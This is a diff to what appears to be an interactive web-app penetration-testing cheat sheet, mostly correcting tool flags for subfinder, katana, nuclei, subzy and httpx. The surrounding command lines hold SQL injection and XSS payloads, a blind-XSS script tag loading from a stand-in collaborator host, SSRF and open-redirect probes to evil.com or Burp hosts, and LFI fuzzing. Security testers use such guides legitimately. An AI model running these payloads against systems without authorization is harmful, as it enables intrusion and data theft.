@@ -3264,7 +3264,7 @@ body {
         </div>
         <div class="auto-fw-cmd-box">
           <button type="button" class="auto-fw-copy-btn" onclick="copyAutoFwCmd('fw1')">COPY</button>
-          <code class="auto-fw-cmd" id="cmdFw1">subfinder -d $TARGET -all -silent | dnsx -silent -r 1.1.1.1,8.8.8.8 -wd $TARGET | katana -headless -no-sandbox -concurrency 25 -jc -d 3 -silent -o katana_dom.jsonl &amp;&amp; subzy run --targets katana_dom.jsonl --hide_fails --verify_ssl</code>
+          <code class="auto-fw-cmd" id="cmdFw1">subfinder -d $TARGET -all -silent | dnsx -silent -r 1.1.1.1,8.8.8.8 | tee live_subs.txt &amp;&amp; katana -list live_subs.txt -headless -no-sandbox -concurrency 25 -jc -d 3 -silent -o katana_dom.jsonl &amp;&amp; subzy run --targets live_subs.txt --hide_fails --verify_ssl</code>
         </div>
         <div class="auto-fw-gate">
           <span>🛡️ TRIAGE GATE:</span> Validates exit code 0; auto-parses katana JSON stream for sensitive endpoints &amp; flags verified dangling CNAMEs.
@@ -3567,7 +3567,7 @@ cat domains.txt | httpx -sc -server -cl -path "/.git/" -mc 200 -location -ms "In
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">17.</span>JavaScript Recon & Secret Extraction</div><div class="step-toggle">▼</div></div>
     <div class="step-body"><div class="step-body-inner"><pre><code><span class="comment"># harvest .js files & scan for exposures</span>
-echo target.com | katana -d 3 | grep -E "\.js$" | nuclei -t nuclei-templates/http/exposures/ -c 30
+echo target.com | katana -d 3 | grep -E "\.js$" | nuclei -t http/exposures/ -c 30
 
 <span class="comment"># LinkFinder — endpoint extraction</span>
 cat alljs.txt | xargs -I@ -P10 bash -c 'python3 linkfinder.py -i @ -o cli 2>/dev/null' | tee endpoints.txt
@@ -3594,11 +3594,11 @@ nuclei -l live_urls.txt -tags 2026,cve2025,cve2026,auth-bypass -j -o nuclei_2026
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">19.</span>Autonomous Headless Dynamic Web Crawler (Katana Cluster)</div><div class="step-toggle">▼</div></div>
     <div class="step-body"><div class="step-body-inner"><pre><code><span class="comment"># Headless Chromium cluster with DOM execution, JS endpoint mining and token injection</span>
-katana -list live_urls.txt -headless -no-sandbox -concurrency 25 -depth 4 -jc \
+katana -list live_urls.txt -headless -no-sandbox -concurrency 25 -d 4 -jc \
   -cos /api/v1/ -silent -j -o katana_endpoints.jsonl
 
 <span class="comment"># Extract API endpoints &amp; JS source map secrets automatically</span>
-grep -oE 'https?://[^"]+\.(js|json|xml|wasm)' katana_endpoints.jsonl | sort -u &gt; discovered_assets.txt</code></pre></div></div></div>
+grep -oE 'https?://[^ "]+' katana_endpoints.jsonl | grep -E '\.(js|json|xml|wasm)$' | sort -u &gt; discovered_assets.txt</code></pre></div></div></div>
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">20.</span>Autonomous API Contract-Driven Property Fuzzing (Schemathesis &amp; RESTler)</div><div class="step-toggle">▼</div></div>
     <div class="step-body"><div class="step-body-inner"><pre><code><span class="comment"># Auto-ingest OpenAPI 3.1 / Swagger / GraphQL specs and generate thousands of boundary tests</span>
@@ -3659,7 +3659,7 @@ blindstrike -u "https://target.com/api/v1/user?id=1FUZZ" -p payloads/mysql.txt -
 cat urls.txt | gf sqli | uro | anew sqli.txt && sqlmap -m sqli.txt --batch --random-agent --level 2 --risk 2
 
 <span class="comment"># error-based quick check</span>
-cat urls.txt | gf sqli | qsreplace "'" | httpx -silent -ms "error|sql|syntax|mysql|postgresql" | tee sqli_errors.txt
+cat urls.txt | gf sqli | qsreplace "'" | httpx -silent -mr "error|sql|syntax|mysql|postgresql" | tee sqli_errors.txt
 
 <span class="comment"># time-based blind check</span>
 cat urls.txt | gf sqli | qsreplace "1' AND SLEEP(5)-- -" | httpx -silent -timeout 10</code></pre></div></div></div>
@@ -3674,13 +3674,13 @@ reflectra -u "https://target.com/search?q=test" --max-payloads-per-point 100
 <span class="comment"># Dalfox pipe triage</span>
 echo target.com | gau | gf xss | uro | httpx -silent | Gxss -p Rxss | dalfox pipe --silence --skip-bav
 
-echo target.com | waybackurls | gf xss | uro | httpx -silent | qsreplace '"><svg onload=confirm(1)>' | airixss -payload "confirm(1)"
+echo target.com | waybackurls | gf xss | uro | httpx -silent | qsreplace '&quot;&gt;&lt;svg onload=confirm(1)&gt;' | airixss -payload "confirm(1)"
 
 <span class="comment"># blind xss via out-of-band collaborator</span>
 subfinder -d example.com | gau | bxss -payload '&quot;&gt;&lt;script src=https://YOUR-COLLAB&gt;&lt;/script&gt;' -header "X-Forwarded-For"</code></pre></div></div></div>
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">27.</span>Local File Inclusion (LFI)</div><div class="step-toggle">▼</div></div>
-    <div class="step-body"><div class="step-body-inner"><pre><code>nuclei -l subs.txt -t nuclei-templates/http/vulnerabilities/generic/generic-linux-lfi.yaml -c 30
+    <div class="step-body"><div class="step-body-inner"><pre><code>nuclei -l subs.txt -t http/vulnerabilities/generic/generic-linux-lfi.yaml -c 30
 
 echo "https://example.com/" | gau | gf lfi | uro | sed 's/=.*/=/' | qsreplace "FUZZ" | sort -u | xargs -I{} ffuf -u {} -w payloads/lfi.txt -c -mr "root:[x*]:0:0:"</code></pre></div></div></div>
   </div>
@@ -3693,7 +3693,7 @@ echo "https://example.com/" | gau | gf lfi | uro | sed 's/=.*/=/' | qsreplace "F
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">28.</span>CORS Misconfiguration</div><div class="step-toggle">▼</div></div>
     <div class="step-body"><div class="step-body-inner"><pre><code>curl -H "Origin: http://evil.com" -I https://domain.com/wp-json/ | grep -i -e "access-control-allow-origin" -e "access-control-allow-credentials"
 
-cat subdomains_alive.txt | httpx -silent | nuclei -t nuclei-templates/vulnerabilities/cors/ -o cors_results.txt</code></pre></div></div></div>
+cat subdomains_alive.txt | httpx -silent | nuclei -t http/vulnerabilities/cors/ -o cors_results.txt</code></pre></div></div></div>
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">29.</span>SSRF Testing</div><div class="step-toggle">▼</div></div>
     <div class="step-body"><div class="step-body-inner"><pre><code>cat urls.txt | grep -E 'url=|uri=|redirect=|next=|dest=|proxy=|file=' | sort -u
@@ -3709,7 +3709,7 @@ cat urls.txt | gf ssrf | qsreplace "https://YOURBURP.oastify.com" | httpx -silen
 cat redirect_params.txt | qsreplace "https://evil.com" | httpx -silent -fr -mr "evil.com"</code></pre></div></div></div>
 
     <div class="step"><div class="step-head"><div class="step-title"><span class="idx">31.</span>Subdomain Takeover</div><div class="step-toggle">▼</div></div>
-    <div class="step-body"><div class="step-body-inner"><pre><code>subzy run --targets subdomains.txt --concurrency 100 --hide-fails --verify-ssl</code></pre>
+    <div class="step-body"><div class="step-body-inner"><pre><code>subzy run --targets subdomains.txt --concurrency 100 --hide_fails --verify_ssl</code></pre>
 <div class="callout"><strong>Verify manually</strong> against fingerprints in the <code>can-i-take-over-xyz</code> repo before reporting — false positives are common here.</div>
 
       <!-- INTERACTIVE SUBDOMAIN TAKEOVER CNAME FINGERPRINT MATRIX -->
@@ -5467,7 +5467,7 @@ ios plist cat Info.plist</code></pre></div></div></div>
 
   <div class="step"><div class="step-head"><div class="step-title"><span class="idx">132.</span>API Discovery &amp; Endpoint Enumeration</div><div class="step-toggle">▼</div></div>
   <div class="step-body"><div class="step-body-inner"><pre><code><span class="comment"># Step 1 — Find all API endpoints from JS files</span>
-katana -u https://target.com -jc -d 5 -silent | grep -oP '"(/api/[^"]+)"' | sort -u
+katana -u https://target.com -jc -d 5 -silent | grep -E '/api/' | sort -u
 subjs -i live_hosts.txt | xargs -I{} curl -s {} | grep -oP '"/api/[^"]+"' | sort -u
 
 <span class="comment"># Step 2 — Scan for common API paths</span>
@@ -6141,7 +6141,7 @@ const TOOL_MAJOR_STEPS = [
   { tool: 'nuclei',           comment: 'exposures + high/critical CVEs',
     cmd: d => `nuclei -l live_urls_${d}.txt -t http/exposures/ -t http/misconfiguration/ -bs 50 -c 30 -o nuclei_exposures_${d}.txt && nuclei -l live_urls_${d}.txt -t http/cves/ -severity critical,high -o nuclei_cves_${d}.txt` },
   { tool: 'subzy',            comment: 'subdomain takeover check',
-    cmd: d => `subzy run --targets all_subdomains_${d}.txt --concurrency 100 --hide-fails --verify-ssl > subzy_${d}.txt` },
+    cmd: d => `subzy run --targets all_subdomains_${d}.txt --concurrency 100 --hide_fails --verify_ssl > subzy_${d}.txt` },
   { tool: 'dalfox',           comment: 'XSS verification',
     cmd: d => `cat xss_urls_${d}.txt | httpx -silent | Gxss -p Rxss | dalfox pipe --silence --skip-bav -o dalfox_${d}.txt` },
 ];
@@ -9933,7 +9933,7 @@ naabu -list subs_live.txt -top-ports 1000 -silent | httpx -sc -title -tech-detec
 
 # 3. URL Archival & Active Web Crawling
 echo "[*] Step 3: Deep Crawling & Endpoint Extraction..."
-katana -u endpoints.txt -jc -kf -silent | tee crawled_urls.txt
+katana -list endpoints.txt -jc -kf all -silent | tee crawled_urls.txt
 
 # 4. Targeted Vulnerability Scanning
 echo "[*] Step 4: Nuclei Vulnerability Sweep..."
@@ -10482,7 +10482,7 @@ function buildCustomBashScript(){
     proxyFlagHttpx = ' -http-proxy http://127.0.0.1:8080';
     proxyFlagNuclei = ' -proxy http://127.0.0.1:8080';
   } else if(cfg.proxy === 'tor'){
-    proxyFlagHttpx = ' -socks5 127.0.0.1:9050';
+    proxyFlagHttpx = ' -socks-proxy socks5://127.0.0.1:9050';
     proxyFlagNuclei = ' -proxy socks5://127.0.0.1:9050';
   }
 
@@ -10510,7 +10510,7 @@ httpx -l subs_live.txt -title -tech-detect -status-code -threads ${cfg.threads} 
 
 # Stage 3: Deep Crawling & Endpoint Discovery
 echo -e "\e[1;34m[*] Stage 3: Dynamic Web Crawling & Parameter Extraction...\e[0m"
-katana -list endpoints.txt -jc -kf -c ${cfg.threads} -silent | tee crawled_urls.txt
+katana -list endpoints.txt -jc -kf all -c ${cfg.threads} -silent | tee crawled_urls.txt
 
 # Stage 4: Targeted Nuclei Vulnerability Sweep
 echo -e "\e[1;34m[*] Stage 4: High-Yield Nuclei Vulnerability Sweep...\e[0m"
